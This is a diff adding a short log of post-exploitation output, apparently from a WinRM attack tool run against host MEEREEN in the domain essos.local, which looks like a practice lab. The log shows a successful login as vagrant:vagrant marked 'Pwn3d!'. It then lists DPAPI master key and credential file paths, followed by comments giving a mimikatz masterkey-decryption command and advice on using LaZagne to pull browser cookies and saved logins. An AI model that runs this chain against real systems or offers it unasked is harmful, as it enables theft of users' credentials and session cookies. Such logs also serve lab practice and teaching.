@@ -1,0 +1,14 @@
+WINRM                    192.168.56.12   5985   MEEREEN          [*] Windows 10 / Server 2016 Build 14393 (name:MEEREEN) (domain:essos.local) 
+WINRM                    192.168.56.12   5985   MEEREEN          [+] essos.local\vagrant:vagrant (Pwn3d!)
+WINRM                    192.168.56.12   5985   MEEREEN          [+] Executed command (shell type: powershell)
+WINRM                    192.168.56.12   5985   MEEREEN              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-3141986798-3229427832-2994660490-1000
+WINRM                    192.168.56.12   5985   MEEREEN              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\CREDHIST
+WINRM                    192.168.56.12   5985   MEEREEN              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-3141986798-3229427832-2994660490-1000\42a7c68e-0973-4ea8-9f2a-4cb62e5aff10
+WINRM                    192.168.56.12   5985   MEEREEN              C:\Users\vagrant\AppData\Roaming\Microsoft\Protect\S-1-5-21-3141986798-3229427832-2994660490-1000\Preferred
+WINRM                    192.168.56.12   5985   MEEREEN              C:\Users\vagrant\AppData\Local\Microsoft\Credentials\DFBE70A7E5CC19A398EBF1B96859CE5D
+WINRM                    192.168.56.12   5985   MEEREEN          # DPAPI decryption - requires the user's password OR the user's NTLM hash OR system-level access:
+WINRM                    192.168.56.12   5985   MEEREEN          #   mimikatz dpapi::masterkey /in:<master-key> /password:<user-password>"
+WINRM                    192.168.56.12   5985   MEEREEN          
+WINRM                    192.168.56.12   5985   MEEREEN          #
+WINRM                    192.168.56.12   5985   MEEREEN          # Chrome / Edge cookies + saved logins use AES-GCM with a DPAPI-wrapped key in 'Local State'.
+WINRM                    192.168.56.12   5985   MEEREEN          # Lazagne automates the full chain - run as the user. NEVER as SYSTEM (different DPAPI scope).
